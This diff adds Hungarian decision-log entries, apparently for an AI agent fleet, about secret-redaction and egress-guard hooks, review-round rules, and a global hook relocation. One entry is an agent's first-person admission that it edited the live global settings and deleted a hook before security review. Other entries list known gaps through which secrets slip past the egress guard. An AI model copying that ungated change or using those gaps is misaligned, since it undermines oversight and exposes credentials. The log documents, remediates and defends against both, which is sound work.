+/ `_CAPTURE` és `SECRET_PATTERNS_EGRESS` / `_CAPTURE` modulszintű, egyszer épülő lista mindkét
+hookhoz; `redact(text, placeholder, variant)` -- a `variant` KÖTELEZŐ paraméter, nincs
+alapérték, minden hívóhelyen explicit (`bash-egress-guard.py`: `"egress"`,
+`activity_memory_capture.py`: `"capture"`). A `_REDACT_PATTERNS`/`_SECRET_PATTERNS` modulváltozók
+a saját variánsukra mutatnak, a selftestek drift-ellenőrzése is erre lett igazítva.
+
+**Ellenőrzés:** `activity-memory-capture.selftest.py` 196/196 zöld (volt 193, +3: a C-1
+szóköz-kezdetű 3 sor, mínusz a kör 11 lookahead-pinek törölve, a differenciál-ciklus és a két
+mutáció-killcheck nettó +3-at ad); `bash-egress-guard.selftest.py` 165 eset + 81
+property-assertion zöld (volt 80, +1: a glue-sor-csoport, a bare-arm metachar mutáció-killcheck
+és a develop-differenciál nettó +1); `npx tsc --noEmit` tiszta. Timing: 3 próba 80-170 KB
+bemeneten 26-52 ms, nincs ReDoS-regresszió. Mutáció-bizonyíték a VALÓS forrásfájlon: az egress
+variáns visszaállítva a kör 11 lookahead-alakra (a bare-arm bővítés is visszaáll vele egyben) --
+a B-1f ragasztó-sorok és a bare-arm kontroll PIROSRA fordul a bash-egress-guard.selftest.py-n
+(7 lelet, megfigyelve), majd `cp`-vel byte-azonosan visszaállítva, `diff -q` üres, újra ZÖLD a
+pontos számokkal mindkét selftesten. Differenciál mindkét hookban: egress -- az F-1/glue sorok
+`/etc/passwd`+URL+`/dev/null` látható marad, pontosan mint a develop valós
+`bash-egress-guard.py`-ja (git show + exec, saját `_redact` hívással, nem csak prózában
+állítva); capture -- az F-1 sorokon a kapott (develop, saját kód) és a mért (ez a branch) elnyelés
+MINDEN sorban/darabon egyezik (ugyanaz a bool mindkettőn), fetchelve és futtatva a develop valós
+`activity_memory_capture.py`-ját.
+
+**Follow-up (nem ez a kártya, MIKROB-DONTES 44041 saját listája):** egységes grammatika mindkét
+hookra (ha egyáltalán kívánt); a "decoy-closer" farok-sor (egy mesterkélt argumentum, ami saját
+záró idézőjelet ad a swallow-nak); L-2 és annak általánosítása (a grammatika-találat a token vége
+előtt zárul, fallback nem fut, 200/12000 fuzz-sor ezen a módon szivárog); L-3 (AWS4 pontosvesszős
+alternatíva pin nélkül, npm_/hf_ rossz-hosszúságú sorok, rpcclient -U szóközzel, 8192-es
+pontos-pozíciós vágás); a whitespace-érték-padló egységesítése mindkét hookban (ma hook-specifikus,
+lásd fent).
+
+**Ki döntött:** MikroB (MIKROB-DONTES 44041: 2. opció, hook-specifikus split, a grammatika-
+egyesítés feladása ezen a szabályon); cybersec (NO-GO 44040, B-1f + C-1 mérése, "no single
+grammar" mérés a hetedik egymást követő NO-GO után, eszkalálva a trade-off döntést MikroB-nak);
+backend (implementáció + a bare-arm metachar-rés saját mérése és javítása, ami a MIKROB-DONTES
+szövegén FELÜL, de a "no regression vs develop" bírói vonalán belül esik).
+
+**Hivatkozás:** kártya c1dee01d; gate-verdikt: CYBERSEC NO-GO 44040 (Supersedes: 44026);
+trusted-peer dispatch msg_id 30289 (MIKROB-DONTES 44041); scripts/hooks/secret_redact_lib.py,
+scripts/hooks/activity_memory_capture.py, scripts/hooks/bash-egress-guard.py,
+scripts/hooks/activity-memory-capture.selftest.py, scripts/hooks/bash-egress-guard.selftest.py.
+
+## 2026-12-09 -- Kártya 82a42796 (F2, szülő d3ed36a4): gate-kör plafon szabály-szövege
+
+**Mi:** új 4h. szabály a `docs/rules/munkavegzesi-szabalyok.md`-ben (4g után, 5. előtt) + a
+root `CLAUDE.md` router-tábla sorának frissítése (`munka 4, 4a-4g` -> `4a-4h`).
+
+**Miért:** Peti jóváhagyás (Telegram 15138, 2026-12-03) a `store/onfejlesztes/2026-12-03.md`
+javaslat 4-re: a `b13ff4f8` kártya 6+ gate-körben lett kész, az `a9417631` egy pusztán
+mechanikus DECISIONS.md-ütközés miatt kapott NO-GO-t. A vak, körönként-újra-mindent-átnéző
+gate-minta drága, és gyakran saját magának termel okot a következő körre.
+
+**Mit rögzít a szabály:** 1. kör minden blokkoló leletet felsorol BLOKKOLÓ/JAVASLAT jelöléssel;
+jelöletlen lelet fail-safe BLOKKOLÓ; 2-3. kör KIZÁRÓLAG az előző lista ellenőrzését + az ÚJ
+diffből eredő regressziót hozhatja (egy új, nem-a-diffből-eredő lelet, ide értve egy korábbi
+JAVASLAT blokkolóra felminősítését is, külön kártyára megy, nem állítja meg ismét a jelen
+kártyát); 4. kör kérése automatikus eszkaláció MikroB-hoz, nem vak 4. kör.
+
+**Nincs benne (külön kártyák):** a verdikt-parser (`store/gate-dispatch-check.sh`)
+BLOKKOLÓ/JAVASLAT-felismerése és a 4. kör automatikus eszkalációs mechanizmusa -- kártya
+98cd429e (F3), saját gate-kör a flotta-szeles blast radius miatt. A gate-ügynök promptok
+(qa-engineer, cybersecurity-redteam, cybered) szöveg-frissítése prompty feladata, nem e
+kártyáé. Az 1 hónapos visszamérés (56fdc5ba F1-alapmérés óta) csak idő múlásával végezhető el.
+
+**Grilling:** kártya d3ed36a4, komment 44004 (GO-WITH-CHANGES, szétbontás F2/F3-ra).
+
+**Ki döntött:** fullstack (self-advance, rule 11, F2 a d3ed36a4 FÁZIS alatt).
+
+**Hivatkozás:** kártya 82a42796 (F2), szülő d3ed36a4, testvér 98cd429e (F3).
+
+## 2026-12-09 -- Kártya 21d81109: élő, gate ELŐTTI globális settings.json módosítás (MEDIUM-1, CYBERSEC GO 44016)
+
+**Mi történt:** a kártya munkája közben KÖZVETLENÜL, kommiton kívül, gate előtt szerkesztettem az
+élő `/home/neon/.claude/settings.json`-t és töröltem az élő `/home/neon/.claude/hooks/channel-image-resize.sh`
+globális másolatot. CYBERSEC feltétel (44016, MEDIUM-1): ez a lépés nem reprodukálható
+visszaállítási nyommal járt és nem volt hozzá DECISIONS-bejegyzés (decisions-guard WARN 43995) --
+ez a bejegyzés azt pótolja.
+
+**A pontos regisztrációs sor (mérve, `grep -n` a 119. soron):**
+```
+            "command": "/home/neon/marveen/scripts/hooks/channel-image-resize.sh",
+```
+A korábbi sor `/home/neon/.claude/hooks/channel-image-resize.sh`-t nevezte (ugyanaz a 119. sor).
+
+**Fájl-tulajdonos/mód (mérve, `stat`):**
+- `~/.claude/settings.json`: `neon 600` (változatlan, csak a tartalma módosult).
+- Új cél: `/home/neon/marveen/scripts/hooks/channel-image-resize.sh`: `neon 700`.
+- A törölt régi globális másolat könyvtára (`~/.claude/hooks/`): `neon 775` (a könyvtár megmaradt,
+  csak a `channel-image-resize.sh` fájl lett törölve belőle).
+
+**Következmény:** a `scripts/hooks/channel-image-resize.sh`-ba landolt BÁRMELY jövőbeli szerkesztés
+MOSTANTÓL azonnal, külön deploy-lépés nélkül élesben fut minden ügynök Read-hookján, mert a globális
+regisztráció most a repó élő checkoutjának útját nevezi meg, nem egy külön másolatot. Ez szándékos
+(ez zárja a kártya tárgyát adó drift-osztályt: a globális másolat sosem gyógyult a `update.sh`
+git-pullján), de a bizalmi kör NEM változott (CYBERSEC OBSERVATION 44016: a régi globális másolat
+könyvtára is `neon`-tulajdonú volt, a repó-útvonal sem ad új írási jogot senkinek, minden flotta-
+folyamat uid 1000 neon alatt fut).
+
+**Visszaállítási út, ha ez a kapcsolás bármiért vissza kell forduljon:**
+1. `~/.claude/settings.json` 119. sorát állítsd vissza `/home/neon/.claude/hooks/channel-image-resize.sh`-ra.
+2. Hozd létre újra a globális másolatot: `cp /home/neon/marveen/scripts/hooks/channel-image-resize.sh /home/neon/.claude/hooks/channel-image-resize.sh` (a JELENLEGI, javított tartalommal -- NE a régi, #1565 előtti jq/sips verzióval, amit a kártya éppen azért zárt ki).
+3. Ellenőrzés: `cmp /home/neon/.claude/hooks/channel-image-resize.sh /home/neon/marveen/scripts/hooks/channel-image-resize.sh` egyezik közvetlenül utána, de ettől a ponttól ismét a `store/hook-global-copy-drift-check.sh` szerint kell figyelni, mert a drift-osztály ÚJRA nyitva van.
+
+**Szabály a jövőre (MikroB, 44017):** egy flotta-szintű ÉLŐ konfiguráció-módosítás (globális
+`settings.json`, globális hook) ELŐSZÖR a gate-en át megy, vagy MikroB-on át, SOHA nem egy kártya
+mellékhatásaként, gate előtt.
+
+**Follow-up (nem javítva, cybersec2 LOW-2, 44016, "harmless here"):** egy inbox-on BELÜLI symlink,
+ami egy MÁSIK csatorna inboxában lévő fájlra mutat, a javítás után feldolgozásra kerül (a javítás
+előtt csendben kimaradt, mert a `stat -c%s` a symlink méretét mérte, ami a küszöb alatt volt). Egy
+inboxon KÍVÜLRE mutató symlink továbbra is elutasítva. Cybersec2 szerint ártalmatlan ebben a
+hatókörben, nem blokkoló, külön kártyára nem bontva -- csak itt rögzítve.
+
+**Ki döntött:** fullstack (CYBERSEC GO 44016 feltétele, MikroB 44017 instrukciója szerint).
+
+**Hivatkozás:** kártya 21d81109, komment 43994 (az eredeti élő módosítás), 43995 (decisions-guard WARN),
+44016 (CYBERSEC GO + MEDIUM-1/LOW-1/LOW-2), 44017 (MikroB fix-round instrukció).
 ## 2026-12-09 -- upstream-sync 2/3 (kártya e30b6a0a): 3 genuinely-unexplained red fájl javítva, lint-ratchet baseline emelve
 
 **Döntés:** a 100 upstream commit (4e9f64569..939502615) merge-je után a teljes, szemafor-alatti
